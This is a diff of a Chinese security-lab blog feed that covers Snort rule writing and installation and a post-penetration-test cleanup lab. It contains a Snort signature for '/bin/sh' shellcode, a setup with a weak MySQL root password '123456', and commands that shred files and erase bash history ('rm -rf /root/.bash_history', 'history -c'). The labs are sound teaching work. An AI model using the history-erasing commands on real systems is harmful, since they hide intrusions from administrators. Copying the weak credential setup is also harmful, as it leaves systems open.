+<p>content关键字是snort中比较重要的一个，它允许用户设置规则，在数据包载荷中搜索指定的内容并触发响应。进行content选项模式匹配时，调用BM模式匹配算法对包内容进行检查，检查时区分大小写。格式为“content:[!]”””;content关键字的选项数据比较复杂，可以包含混合的文本和二进制数据。二进制数据一般包含在管道符号（“|”）中，表示为十六进制字节码。alerttcpanyany-&gt;192.168.12.0/24143(content:&quot;|90C8C0FFFFFF|/bin/sh&rdquo;;msg:“IMAPbufferoverflow!”;sid:1000008;)</p>
+<p>根据上面的操作，在local.rules文件中已经添加了一些内容，下面在full报警模式下，ping访问记录警告。首先再次编辑local.rules文件，最终效果如下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-ca3a54515aa7.webp">
+        <img src="/images/ids/ids-ca3a54515aa7.webp"
+             alt="入侵检测规则编写 配图 12"
+             
+             loading="lazy" decoding="async" width="1440" height="546"/>
+    </a>
+</div>
+</p>
+<p>新打开一个终端执行命令cd/var/log/snort切换路径，ls查看路径并无任何文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-056188ace3b1.webp">
+        <img src="/images/ids/ids-056188ace3b1.webp"
+             alt="入侵检测规则编写 配图 13"
+             
+             loading="lazy" decoding="async" width="838" height="111"/>
+    </a>
+</div>
+</p>
+<p>输入命令snort-c/etc/snort/snort.conf-Afull。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-e3ed0dc7b0ed.webp">
+        <img src="/images/ids/ids-e3ed0dc7b0ed.webp"
+             alt="入侵检测规则编写 配图 14"
+             
+             loading="lazy" decoding="async" width="1440" height="788"/>
+    </a>
+</div>
+</p>
+<p>重新打开一个终端再次查看/var/log/snort文件夹下的内容，已经生成了alert文件和snort.log文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-bb66befd785a.webp">
+        <img src="/images/ids/ids-bb66befd785a.webp"
+             alt="入侵检测规则编写 配图 15"
+             
+             loading="lazy" decoding="async" width="757" height="106"/>
+    </a>
+</div>
+</p>
+<p>alert文件中的内容就是在full报警模式下，配置规则进行验证所产生的警告记录。然后输入命令tail-f/var/log/snort/alert等待查看alert文件中的内容。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-892864a3fbd8.webp">
+        <img src="/images/ids/ids-892864a3fbd8.webp"
+             alt="入侵检测规则编写 配图 16"
+             
+             loading="lazy" decoding="async" width="981" height="76"/>
+    </a>
+</div>
+</p>
+<p>切换到windows7虚拟机中，打开cmd命令窗口。执行普通命令ping192.168.12.133。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-995dcc47e365.webp">
+        <img src="/images/ids/ids-995dcc47e365.webp"
+             alt="入侵检测规则编写 配图 17"
+             
+             loading="lazy" decoding="async" width="886" height="513"/>
+    </a>
+</div>
+</p>
+<p>切换回centos中，查看tail-f/var/log/snort/alert窗口并没有新数据产生。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-892864a3fbd8.webp">
+        <img src="/images/ids/ids-892864a3fbd8.webp"
+             alt="入侵检测规则编写 配图 18"
+             
+             loading="lazy" decoding="async" width="981" height="76"/>
+    </a>
+</div>
+</p>
+<p>再次切换回windows机器中，输入ping-i65192.168.12.133。-i可以指定生存时间字段值。-i必须指定为65，要与在rules规则配置的ttl值相同。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-d154d229778a.webp">
+        <img src="/images/ids/ids-d154d229778a.webp"
+             alt="入侵检测规则编写 配图 19"
+             
+             loading="lazy" decoding="async" width="874" height="397"/>
+    </a>
+</div>
+</p>
+<p>切换centos7虚拟机。再次查看tail-f/var/log/snort/alert的窗口，可以看到产生了报警数据，包含了sid（规则编号)，报警信息等，就是上面规则中的设置信息。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-eaa83859c7af.webp">
+        <img src="/images/ids/ids-eaa83859c7af.webp"
+             alt="入侵检测规则编写 配图 20"
+             
+             loading="lazy" decoding="async" width="1102" height="658"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Snort 基础环境安装配置</title>
+      <link>https://yuexuan521.github.io/zh/posts/snort%E5%9F%BA%E7%A1%80%E7%8E%AF%E5%A2%83%E5%AE%89%E8%A3%85%E9%85%8D%E7%BD%AE/</link>
+      <pubDate>Sat, 14 Nov 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/snort%E5%9F%BA%E7%A1%80%E7%8E%AF%E5%A2%83%E5%AE%89%E8%A3%85%E9%85%8D%E7%BD%AE/</guid>
+      <description>完成 Snort 在实验环境中的安装、依赖配置与基础运行验证，为后续规则编写和入侵检测实验做准备。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>熟悉Snort基础环境的搭建和安装配置。</p>
+<h2 id="知识点">【知识点】</h2><p>Snort，Snort部署。</p>
+<h2 id="实验原理">【实验原理】</h2><p>Snort是一个跨平台、轻量级的网络入侵检测工具，从入侵检测的分类上看，Snort应当属于基于网络的误用检测。针对每一种入侵行为，都提炼出它的特征并按照规范写成规则，从而形成一个规则库，将捕获的数据包对照规则库逐一匹配，若匹配成功，则认为该入侵行为成立。</p>
+<p>直至今天，Snort已发展成为一个具有多平台(Multi-Platform)、实时(Real-Time)流量分析、网络IP数据包(Pocket)记录等特性的强大的网络入侵检测/防御系统(NetworkIntrusionDetection/PreventionSystem)，即NIDS/NIPS。</p>
+<p>Snort有三种工作模式：嗅探器、数据包记录器、网络入侵检测系统。</p>
+<p>嗅探器模式仅仅是从网络上读取数据包并作为连续不断的流显示在终端上。</p>
+<p>数据包记录器模式把数据包记录到硬盘上。</p>
+<p>网络入侵检测模式是最复杂的，而且是可配置的。我们可以让snort分析网络数据流以匹配用户定义的一些规则，并根据检测结果采取一定的动作。后面的实验会对这三种模式进行详细介绍。</p>
+<p>Snort能够对网络上的数据包进行抓包分析，但区别于其它嗅探器的是，它能根据所定义的规则进行响应及处理。Snort通过对获取的数据包，进行各规则的分析后，根据规则链，可采取Activation（报警并启动另外一个动态规则链）、Dynamic（由其它的规则包调用）、Alert（报警）、Pass（忽略）和Log（不报警但记录网络流量）五种响应的机制。</p>
+<p>Snort有数据包嗅探，数据包分析，数据包检测，响应处理等多种功能，每个模块实现不同的功能，各模块都是用插件的方式和Snort相结合，功能扩展方便。例如，预处理插件的功能就是在规则匹配误用检测之前运行，完成TIP碎片重组，http解码，telnet解码等功能，处理插件完成检查协议各字段，关闭连接，攻击响应等功能，输出插件将得理后的各种情况以日志或警告的方式输出。</p>
+<p>Snort的结构由4大软件模块组成，它们分别是：</p>
+<p>数据包嗅探模块——负责监听网络数据包，对网络进行分析；</p>
+<p>预处理模块——该模块用相应的插件来检查原始数据包，从中发现原始数据的“行为”，如端口扫描，IP碎片等，数据包经过预处理后才传到检测引擎；</p>
+<p>检测模块——该模块是Snort的核心模块。当数据包从预处理器送过来后，检测引擎依据预先设置的规则检查数据包，一旦发现数据包中的内容和某条规则相匹配，就通知报警模块；</p>
+<p>报警/日志模块——经检测引擎检查后的Snort数据需要以某种方式输出。如果检测引擎中的某条规则被匹配，则会触发一条报警，这条报警信息会通过网络、UNIXsocket、WindowsPopup(SMB)、SNMP协议的trap命令传送给日志文件，甚至可以将报警传送给第三方插件（如SnortSam），另外报警信息也可以记入SQL数据库。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>操作系统：Centos7</li>
+<li>其他：Snort，Libdnet，Libpcap，Daq</li>
+</ul>
+<h2 id="实验目标">【实验目标】</h2><p>对Snort的基础环境进行搭建配置。</p>
+<h2 id="实验步骤">【实验步骤】</h2><p>在本实验开始前，需要首先安装一些依赖，由于实验环境无法联网，下面的依赖都已经提前安装完成，无需进行操作：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">yum</span> <span class="n">install</span> <span class="o">-</span><span class="n">y</span> <span class="n">gcc</span> <span class="n">gcc</span><span class="o">-</span><span class="n">c</span><span class="o">++</span> <span class="n">flex</span> <span class="n">bison</span> <span class="n">zlib</span><span class="o">-</span><span class="n">devel</span> <span class="n">libxml2</span> <span class="n">pcre</span><span class="o">*</span> <span class="n">tcpdump</span> <span class="n">git</span> <span class="n">libtool</span> <span class="n">curl</span> <span class="n">man</span> <span class="n">make</span><span class="o">.</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="err">安装</span> <span class="n">php</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">yum</span> <span class="n">install</span> <span class="o">-</span><span class="n">y</span> <span class="n">httpd</span> <span class="n">php</span> <span class="n">php</span><span class="o">-</span><span class="n">mysql</span> <span class="n">php</span><span class="o">-</span><span class="n">gd</span> <span class="err">安装</span><span class="n">Mysq1</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">rpm</span> <span class="o">-</span><span class="n">ivh</span> <span class="n">mysq157</span><span class="o">-</span><span class="n">community</span><span class="o">-</span><span class="n">release</span><span class="o">-</span><span class="n">e17</span><span class="o">-</span><span class="mf">7.</span> <span class="n">noarch</span><span class="o">.</span> <span class="n">rpm</span><span class="o">--</span><span class="n">force</span> <span class="o">--</span><span class="n">nodeps</span> <span class="n">yum</span> <span class="n">install</span> <span class="n">mysql</span><span class="o">-</span><span class="n">server</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">yum</span> <span class="n">install</span> <span class="n">mysql</span><span class="o">-</span><span class="n">community</span><span class="o">-</span><span class="n">devel</span><span class="o">.</span> <span class="n">x8664</span> <span class="err">开机启动</span> <span class="n">mysq1和</span> <span class="n">apache</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">systemctl</span> <span class="n">enable</span> <span class="n">mysqld</span> <span class="n">systemctl</span> <span class="n">enable</span> <span class="n">httpd</span> <span class="err">为</span><span class="n">mysq1设置密码</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">systemctl</span> <span class="n">start</span> <span class="n">mysqld</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">grep</span> <span class="s2">&#34;password&#34;</span><span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">mysqld</span><span class="o">.</span><span class="n">log</span> <span class="n">set</span> <span class="n">global</span> <span class="n">validate</span> <span class="n">password</span> <span class="n">policy</span><span class="o">=</span><span class="n">LOW</span><span class="p">;</span> <span class="n">set</span> <span class="n">global</span> <span class="n">validate</span> <span class="n">password</span> <span class="n">length</span><span class="o">=</span><span class="mi">6</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">ALTER</span> <span class="n">USER</span> <span class="s1">&#39;root&#39;</span><span class="err">@</span><span class="s1">&#39;localhost IDENTIFIED BY 123456&#39;</span><span class="p">;</span> 
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>实验安装snort所需要的软件包都已经放在/root/snort目录下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-41a549d3f2db.webp">
+        <img src="/images/ids/ids-41a549d3f2db.webp"
+             alt="Snort 基础环境安装配置：【实验步骤】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1102" height="151"/>
+    </a>
+</div>
+</p>
+<h3 id="1libdnet">1.Libdnet</h3><p>进入到/root/snort目录下，然后解压libdnet-1.12.tgz，输入命令tar zxf libdnet-1.12.tgz解压，然后进入到libdnet-1.12目录下，再执行./configure &amp;&amp; make &amp;&amp; make install进行安装编译。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5d24f851bda3.webp">
+        <img src="/images/ids/ids-5d24f851bda3.webp"
+             alt="Snort 基础环境安装配置：1.Libdnet 配图 2"
+             
+             loading="lazy" decoding="async" width="894" height="178"/>
+    </a>
+</div>
+</p>
+<h3 id="2libpcap">2.Libpcap</h3><p>进入/root/snort目录，解压libpcap-1.5.3.tar.gz，并进入libpcap-1.5.3下，执行./configure &amp;&amp; make &amp;&amp; make install，完成libpcap的编译安装。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-2bccf77f6e84.webp">
+        <img src="/images/ids/ids-2bccf77f6e84.webp"
+             alt="Snort 基础环境安装配置：2.Libpcap 配图 3"
+             
+             loading="lazy" decoding="async" width="892" height="132"/>
+    </a>
+</div>
+</p>
+<h3 id="3daq">3.Daq</h3><p>进入/root/snort目录，输入命令tarzxfdaq-2.0.4.tar.gz解压daq-2.0.4.tar.gz文件。使用cd命令切换到daq-2.0.4的目录下。执行命令“./configure”对daq-2.0.4进行配置。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-f847aa40fb6d.webp">
+        <img src="/images/ids/ids-f847aa40fb6d.webp"
+             alt="Snort 基础环境安装配置：3.Daq 配图 4"
+             
+             loading="lazy" decoding="async" width="679" height="112"/>
+    </a>
+</div>
+</p>
+<p>得到如下反馈信息说明，说明正确安装。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-9948444d6db4.webp">
+        <img src="/images/ids/ids-9948444d6db4.webp"
+             alt="Snort 基础环境安装配置：3.Daq 配图 5"
+             
+             loading="lazy" decoding="async" width="583" height="262"/>
+    </a>
+</div>
+</p>
+<p>执行命令make&amp;&amp;makeinstall进行安装。得到如下信息说明安装成功。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-e19410370ef7.webp">
+        <img src="/images/ids/ids-e19410370ef7.webp"
+             alt="Snort 基础环境安装配置：3.Daq 配图 6"
+             
+             loading="lazy" decoding="async" width="939" height="286"/>
+    </a>
+</div>
+</p>
+<h3 id="4snort">4.Snort</h3><p>和前面其他软件的安装方法一样，首先进入/root/snort目录，然后解压snort再使用命令cdsnort-2.9.7.0进入snort的目录，执行命令“./configure”对snort-2.9.7.0进行配置。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-ace7f7164b36.webp">
+        <img src="/images/ids/ids-ace7f7164b36.webp"
+             alt="Snort 基础环境安装配置：4.Snort 配图 7"
+             
+             loading="lazy" decoding="async" width="912" height="169"/>
+    </a>
+</div>
+</p>
+<p>配置完成信息如下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-eb68167d674f.webp">
+        <img src="/images/ids/ids-eb68167d674f.webp"
+             alt="Snort 基础环境安装配置：4.Snort 配图 8"
+             
+             loading="lazy" decoding="async" width="733" height="334"/>
+    </a>
+</div>
+</p>
+<p>自己在编译安装过程中可能会出现问题，可能是依赖包没有安装，安装相应依赖包即可，这里已经提前安装可以直接编译安装。
+5执行命令make&amp;&amp;makeinstall进行安装，安装完成如下图。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-0113b362e90c.webp">
+        <img src="/images/ids/ids-0113b362e90c.webp"
+             alt="Snort 基础环境安装配置：4.Snort 配图 9"
+             
+             loading="lazy" decoding="async" width="913" height="345"/>
+    </a>
+</div>
+</p>
+<h3 id="5snort">5.Snort</h3><p>的配置依次执行以下命令，新建一些snort需要的文件夹。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-6086f05e6ec0.webp">
+        <img src="/images/ids/ids-6086f05e6ec0.webp"
+             alt="Snort 基础环境安装配置：5.Snort 配图 10"
+             
+             loading="lazy" decoding="async" width="988" height="175"/>
+    </a>
+</div>
+</p>
+<p>然后再为snort创建一个白名单文件和一个黑名单文件。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-84ac080102e1.webp">
+        <img src="/images/ids/ids-84ac080102e1.webp"
+             alt="Snort 基础环境安装配置：5.Snort 配图 11"
+             
+             loading="lazy" decoding="async" width="987" height="118"/>
+    </a>
+</div>
+</p>
+<p>并将所需配置文件复制到相应文件夹中。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-5b1945803afd.webp">
+        <img src="/images/ids/ids-5b1945803afd.webp"
+             alt="Snort 基础环境安装配置：5.Snort 配图 12"
+             
+             loading="lazy" decoding="async" width="1345" height="196"/>
+    </a>
+</div>
+</p>
+<p>编辑snort的配置文件，执行命令vim/etc/snort/snort.conf，修改路径变量为放置规则的文件路径。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-8e44dfc2e4b5.webp">
+        <img src="/images/ids/ids-8e44dfc2e4b5.webp"
+             alt="Snort 基础环境安装配置：5.Snort 配图 13"
+             
+             loading="lazy" decoding="async" width="1197" height="543"/>
+    </a>
+</div>
+</p>
+<p>设置log目录configlogdir:/var/log/snort。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-d90328f9426d.webp">
+        <img src="/images/ids/ids-d90328f9426d.webp"
+             alt="Snort 基础环境安装配置：5.Snort 配图 14"
+             
+             loading="lazy" decoding="async" width="1279" height="355"/>
+    </a>
+</div>
+</p>
+<p>添加配置输出插件outputunified2:filenamesnort.log,limit128，保存退出。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-62f5ae0e1927.webp">
+        <img src="/images/ids/ids-62f5ae0e1927.webp"
+             alt="Snort 基础环境安装配置：5.Snort 配图 15"
+             
+             loading="lazy" decoding="async" width="1327" height="388"/>
+    </a>
+</div>
+</p>
+<p>解压/root/snort下的rules文件至/etc/snort/下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-45d65c7a364c.webp">
+        <img src="/images/ids/ids-45d65c7a364c.webp"
+             alt="Snort 基础环境安装配置：5.Snort 配图 16"
+             
+             loading="lazy" decoding="async" width="1110" height="112"/>
+    </a>
+</div>
+</p>
+<p>解压后，将文件sid-msg.map复制到/etc/snort目录下。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/ids/ids-c0824b626839.webp">
+        <img src="/images/ids/ids-c0824b626839.webp"
+             alt="Snort 基础环境安装配置：5.Snort 配图 17"
+             
+             loading="lazy" decoding="async" width="945" height="82"/>
+    </a>
+</div>
+</p>
+<p>输入命令snort-T-ieth0-c/etc/snort/snort.conf，进行测试。-T参数为测试的意思，-i指定接口，-c指定配置文件。(如果提示失败缺少libsfbpf.so.0依赖，那么先执行命令“ldconfig”，然后再次执行snort的测试命令)。</p>
+<p>得到返回“successful”字样说明，安装及配置成功。</p>
 ]]></content:encoded>
     </item>
     <item>
@@ -6531,1743 +8571,6 @@ SID：S-1-5-域-502，KRBTGT：密钥分发中心 (KDC) 服务使用的服务帐
 <p>替换完成，左上角为红色部分，表示为未保存状态，按住ctrl+s，保存文档。</p>
 <p>以管理员身份打开命令提示符执行命令：net user test /del，删除系统中名为test的恶意账户；再次执行命令：net localgroup administrators，删除恶意账户后再次验证本地系统管理员组中恶意账户是否存在，可以发现test恶意账户已被删除。</p>
 <h2 id="实验结论">【实验结论】</h2><p>通过上述操作，在渗透测试过程中对目标进行各个阶段的渗透，了解并掌握渗透测试的基本流程。</p>
-]]></content:encoded>
-    </item>
-    <item>
-      <title>渗透测试过程痕迹清除</title>
-      <link>https://yuexuan521.github.io/zh/posts/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E8%BF%87%E7%A8%8B%E7%97%95%E8%BF%B9%E6%B8%85%E9%99%A4/</link>
-      <pubDate>Sat, 31 Oct 2026 09:00:00 +0800</pubDate>
-      <guid>https://yuexuan521.github.io/zh/posts/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95%E8%BF%87%E7%A8%8B%E7%97%95%E8%BF%B9%E6%B8%85%E9%99%A4/</guid>
-      <description>分别将目标系统中不同主机中在渗透测试人员渗透攻击过程中滞留的恶意攻击对象分别进行清除。</description>
-      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>分别将目标系统中不同主机中在渗透测试人员渗透攻击过程中滞留的恶意攻击对象分别进行清除。</p>
-<h2 id="知识点">【知识点】</h2><p>文件销毁、用户删除</p>
-<h2 id="实验原理">【实验原理】</h2><h2 id="软件工具">【软件工具】</h2><ul>
-<li>服务器：Windows Server 2008 1台；防火墙 1台；Windows 10 1台；centos 7 1台；</li>
-<li>交换机/路由：交换机 4台；路由器 1台；</li>
-<li>软件：mysql；ssh；</li>
-</ul>
-<h2 id="实验拓扑">【实验拓扑】</h2><h2 id="实验预期">【实验预期】</h2><p>1.域控服务器痕迹清除；
-2.域成员主机1痕迹清除；
-3.门户网站1服务器痕迹清除；
-4.门户网站2服务器痕迹清除。</p>
-<h2 id="实验步骤">【实验步骤】</h2><h3 id="1域控服务器痕迹清除">1.域控服务器痕迹清除</h3><h3 id="1清除滞留在域控服务器中的木马程序">（1）清除滞留在域控服务器中的木马程序</h3><p>渗透测试人员在渗透攻击中为了实现对域控服务器实现权限维持的目的，在域控服务器中上传木马文件并利用其创建恶意的任务计划，上传木马文件的路径为C:\Users\Administrator\AppData。</p>
-<p>选择名称为“shell”的恶意木马文件，然后通过组合键：Shift+Delete对该木马文件进行永久性删除，在所弹出的对话框中点击“是(Y)”按钮。</p>
-<p>然而在删除操作过程中，系统提示“文件正在使用”。</p>
-<p>此时需要通过组合键：Ctrl+Alt+Delete，进入任务管理器界面，然后找到名称为“shell”的运行程序，然后单击右键选择“结束”选项，终止正在运行的木马程序。</p>
-<p>终止恶意木马文件运行后，再次通过Shift+Delete组合键对该木马文件进行永久性删除，此时木马文件被成功删除。</p>
-<h3 id="2清除域控服务器中的任务计划痕迹">（2）清除域控服务器中的任务计划痕迹</h3><p>查看域控服务器中是否包含恶意行为的任务计划。打开域控服务器运行窗口并输入taskschd.msc，点击“确定”按钮，打开系统任务计划管理器。进入任务计划管理器页面中可以发现存在一个名为“test”的任务计划，该任务计划是渗透测试人员在子任务10.2.1实施过程中用于域控权限维持所创建的，此时该任务计划状态为“正在运行”。</p>
-<p>选择名为“test”的恶意任务计划，单击右键选择“删除(D)”选项，将该恶意任务计划进行删除。在系统所弹出的对话框中点击“是(Y)”按钮，即可对目标任务计划完成删除。</p>
-<h3 id="3删除域控服务器中的所滞留的恶意账户">（3）删除域控服务器中的所滞留的恶意账户</h3><p>查询域控服务器中所滞留的恶意用户。执行命令：net user /domain，发现域控服务器中存在一个名为demo的恶意域用户；再次执行命令：net group “Domain Admins” /domain，查询到当前demo用户属于Domain Admins组，拥有域管理权限。</p>
-<p>删除所发现恶意域管理用户。执行命令：net user demo /del /domain，删除域控服务器中所存在的恶意用户；再次执行命令：net user “Domain Admins” /domain，查询域管理员组中名为demo的恶意域用户是否存在。</p>
-<h3 id="2域成员主机1痕迹清除">2.域成员主机1痕迹清除</h3><p>查询内网主机1特定路径下可被恶意利用的工具。打开C:\Users\xiaowang.ZHIDA\AppData文件夹，可以查看到当前文件夹下并无任何可被利用的恶意文件，但需要注意的是，渗透测试人员在渗透攻击过程中，将所有恶意文件上传至该文件夹路径下，并将所上传的所有文件进行隐藏。</p>
-<p>去除当前路径下所有隐藏目录和文件的隐藏属性，并对其执行删除操作。执行命令：attrib –h ./<em>，显示当前目录下所有包含隐藏属性的文件，再次执行命令：attrib –h ./</em> /d，显示当前目录下的所有包含隐藏属性的文件夹，可以发现，在内网主机1的C:\Users\Administrator\AppData文件夹下包含多项渗透测试过程中所滞留的工具。</p>
-<p>在删除过程中，当删除名为“lcx.exe”的文件时，系统提示“文件正在使用”窗口，表明当前程序文件正在系统后台运行，与此相同的还有srvany.exe程序文件，如图11-16所示。需要通过组合键：Ctrl+Alt+Delete打开系统任务管理器，并在其中分别将lcx.exe和srvany.exe运行任务进行结束。</p>
-<p>结束所需删除程序文件所关联的后台运行任务后，返回目标文件夹，再次选择lcx.exe和srvany.exe文件，通过Shift+Delete组合键删除，可以发现目标文件被成功删除。</p>
-<h3 id="3门户网站1服务器痕迹清除">3.门户网站1服务器痕迹清除</h3><h3 id="1删除系统中滞留且伴有恶意风险的代理工具">（1）删除系统中滞留且伴有恶意风险的代理工具</h3><p>查询系统中滞留的代理工具。执行命令：ls /bin | grep ew，查看当前Linux Web服务器中所滞留的ew代理工具存储路径；再次执行命令：ls /bin | grep frp，查询是否包含frp相关的代理工具，可以发现当前系统中存在frp客户端和服务端工具。</p>
-<p>删除系统中滞留的代理工具。分别执行命令：rm –rf /bin/ew和rm –rf /bin/frp*，删除Linux Web服务器中的ew和frp代理工具。删除完毕后，再次对系统中的代理工具进行查询，此时发现所有代理工具均已被成功删除。</p>
-<h3 id="2frp代理工具配置文件销毁">（2）Frp代理工具配置文件销毁</h3><p>查询Linux Web服务器中frp相关的配置文件。执行命令：ls /tmp | grep frp*，可以发现Linux Web服务器/tmp路径下存在关于frp代理工具的客户端和服务端配置文件。</p>
-<p>销毁代理隧道服务端配置文件。执行命令：shred –fuzv –n 8 /tmp/frpc.ini，使用shred命令删除一个文件之后，文件中的数据会被多次随机覆写，相当于执行的是清除级别的销毁数据操作。其中，-f参数指定必要时修改权限以使目标可写；-u参数指定覆盖后截断并删除文件；-z参数指定添加最后一个零覆盖以隐藏清除动作；-v参数指定显示命令执行详细信息；-n参数指定覆盖的次数为8次（默认为3次）。</p>
-<p>销毁代理隧道服务端配置文件。执行命令：shred –fuzv –n 8 /tmp/frps.ini，将frp工具服务端配置文件进行多次随机覆写，使其被销毁。</p>
-<p>验证代理隧道配置文件销毁结果。分别执行命令：cat /tmp/frpc.ini、cat /tmp/frps.ini，分别查询代理隧道客户端和服务端配置文件是否被销毁，可以发现所有配置文件均已被销毁。</p>
-<h3 id="3请出去系统历史命令">（3）请出去系统历史命令</h3><p>当用户登录Shell后，新执行的命令会记录在缓存中，并且在用户退出时追加至命令历史文件中，也就是用户主目录下的“.bash_history”，渗透测试人员需要查询历史命令，并将其进行清理。执行命令：head -n 10 /root/.bash_history，利用head命令显示root/.bash_history文件中的前10行内容，其中-n参数指定要显示的行数。</p>
-<p>清除系统命令历史记录并对其进行清除。执行命令：rm -rf /root/.bash_history，删除.bash_history文件；执行命令：history –c，清除系统执行命令历史记录；执行清除操作后，再次执行history命令对清除结果进行验证，可以发现系统命令历史记录已经被成功清除。</p>
-<h3 id="4门户网站2服务器痕迹清除">4.门户网站2服务器痕迹清除</h3><h3 id="1删除主机中滞留的恶意账户">（1）删除主机中滞留的恶意账户</h3><p>查询渗透测试人员用于权限维持时所创建的恶意账户。执行命令：net user，查询Windows Web服务器中所存在的账户，可以发现存在名为test和hacker的恶意账户；执行命令：net localgroup administrators，查询系统本地管理员组中所包含的账户，根据结果可以发现test和hacker恶意账户也在其中。</p>
-<p>删除已发现的恶意账户。执行命令：net user test /del，删除系统中名为test的恶意账户；执行命令：net user hacker /del，删除系统中名为hacker的恶意账户；再次执行命令：net localgroup administrators，删除恶意账户后再次验证本地系统管理员组中恶意账户是否存在，可以发现test和hacker恶意账户已被删除。</p>
-<h3 id="2删除主机中滞留的克隆账户">（2）删除主机中滞留的克隆账户</h3><p>在渗透攻击过程中，渗透测试人员为了能够更加隐蔽地在Windows Web服务器中进行账户登录使用，特意在Windows Web服务器中创建了名为demo$的克隆账户，该账户拥有与系统administrator账户相同注册表F值，为了消除渗透测试项目结束后带来的不必要的安全风险，现需将该克隆账户进行删除。在系统开始工具栏打开搜索栏，输入regedit关键字，然后右键单击搜索到的regedit.exe程序，选择“以管理员身份运行(A)”选项，打开系统注册表。</p>
-<p>默认情况下，系统administrator账户无针对注册表SAM项的访问权限，右键点击SAM项，然后选择“权限(F)”选项。在SAM权限设置窗口中，添加administrator账户，并为其赋予完全控制权限，最后点击“确定”按钮。</p>
-<p>添加完administrator账户权限后，通过F5功能键进行刷新，此时即可访问注册表的SAM项。在注册表的系统账户中可以发现administrator账户的F值和demo账户的F值内容相同，因此可以确定当前demo账户为克隆账户。</p>
-<p>对于已经发现的克隆账户，渗透测试人员需要分别删除该账户的注册表信息。首先删除克隆账户的Names信息，在注册表中选择demo$账户，单击右键选择“删除(D)”选项，然后在弹出的对话框中选择“是(Y)”按钮。</p>
-<p>然后利用相同方式，删除克隆账户的Users信息。</p>
-<p>完成注册表信息删除后，接下来进行结果验证。执行命令：net user demo$，可以发现执行结果中提示“找不到用户名”，因此可以判断当前系统中的克隆账户已被成功删除。</p>
-<p>需要注意的是，在完成系统克隆账户删除操作后，为了避免潜在的网络安全威胁发生，渗透测试人员还需要在注册表中去除administrator账户针对SAM项的访问权限。</p>
-<h2 id="实验结论">【实验结论】</h2><p>通过上述操作，分别将目标系统中不同主机中在渗透测试人员渗透攻击过程中滞留的恶意攻击对象分别进行清除，符合实验预期。</p>
-]]></content:encoded>
-    </item>
-    <item>
-      <title>横向渗透内网工单系统</title>
